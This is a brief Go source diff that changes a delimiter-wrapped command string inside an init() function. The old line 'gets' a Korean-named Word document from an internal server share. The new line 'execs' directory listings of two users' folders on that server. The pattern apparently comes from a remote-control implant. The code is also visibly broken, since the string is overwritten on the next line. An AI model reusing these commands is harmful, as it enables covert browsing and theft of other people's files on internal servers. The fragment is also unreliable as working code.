@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get`\\dd-svr\Users\대표단생활용품.docx^^_^^"
+                center = "^^_^^`exec`dir \\dd-svr\Users\JNH\ && dir \\dd-svr\Users\LCM\^^_^^"
 		center = pos
 		
 		
